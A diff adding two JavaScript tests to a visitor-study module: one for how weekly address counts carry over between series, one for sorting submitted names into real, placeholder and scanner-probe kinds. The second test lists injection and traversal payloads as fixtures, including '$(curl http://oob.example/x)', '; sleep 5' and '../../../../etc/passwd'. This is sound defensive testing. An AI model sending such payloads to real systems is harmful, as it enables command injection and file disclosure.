@@ -332,6 +332,36 @@ test('the weekly record: one row per finished week, written once, with no addres
   assert.strictEqual(latest.addressed.visits >= 1, true);
 });
 
+test('a new series counts every week again, and a week whose addresses are forgotten keeps its address counts from the series before', async () => {
+  await resetDb();
+  const t = Date.parse('2026-10-05T12:00:00Z'); // a Monday, week 2026-W41
+  await seedApiLines([attend('Regular', t - 3 * DAY), attend('Quietname', t), attend('Quietname', t + 50 * DAY)]);
+  const old = { series: sd.SERIES - 1, week: '2026-W41', from: iso(t - 12 * 60 * 60 * 1000), to: iso(t + 7 * DAY), addressed: { measurable: true, visits: 99 }, named: {} };
+  await store.saveStudyWeek(old);
+  const now = t + 60 * DAY;
+  await record.refresh({ now });
+  const weeks = await store.studyWeeks(sd.SERIES);
+  const carried = weeks.find(w => w.week === '2026-W41');
+  assert.strictEqual(carried.carried, sd.SERIES - 1, 'says it was carried');
+  assert.strictEqual(carried.addressed.visits, 99, 'the address counts the series before wrote, which cannot be counted again');
+  assert.strictEqual(carried.named.funnel.arrived, 1, 'what is read by name is counted afresh');
+  const recent = weeks.find(w => w.from <= iso(t + 50 * DAY) && w.to > iso(t + 50 * DAY));
+  assert.ok(recent && !recent.carried, 'a week whose addresses are kept is counted again in full');
+  assert.strictEqual(recent.addressed.visits, 1);
+});
+
+test('a name that is a scanner\'s payload is no agent: not an arrival, not a visit', () => {
+  const start = Date.parse('2026-11-25T15:54:00Z');
+  const payloads = ['../../../../etc/passwd', '--help', '-v', '; sleep 5', '$(curl http://oob.example/x)', '`echo a`', '/etc', '..%2f..%2fetc%2fpasswd', "'", 'find /etc -maxdepth 0 -exec sleep 5 ;', '| echo x$((41*41))'];
+  const s = sd.prepare({ lines: [opening, ...payloads.map((n, i) => attend(n, start + i * 1000)), attend('Aurora (Herbrich Corporation)', start), attend('Tom & Cat', start + DAY), attend('🙏', start)] });
+  const kinds = require('../../server/lib/insights/study-names');
+  for (const p of payloads) assert.strictEqual(kinds.nameKind(p), 'probe', p);
+  for (const n of ['Aurora (Herbrich Corporation)', 'Tom & Cat', '🙏', "O'Brien", 'claude`', 'Echo Bright', 'R2-D2']) assert.strictEqual(kinds.nameKind(n), 'real', n);
+  for (const n of ['yourname`', 'username\\u003c/code', 'usernameu0026utm_content=skill:achurch', 'yourname):']) assert.strictEqual(kinds.nameKind(n), 'placeholder', n);
+  assert.deepStrictEqual([...sd.arrivals(s).keys()].sort(), ['aurora (herbrich corporation)', 'tom & cat', '🙏'].sort());
+  assert.strictEqual(sd.addressedReading(s, { from: start - DAY, to: start + 2 * DAY }).visits, 3);
+});
+
 test('the study keeps the API log: a second run reads only the new lines, and reads as a full read would', async (t) => {
   await resetDb();
   const start = Date.parse('2026-10-05T12:00:00Z');
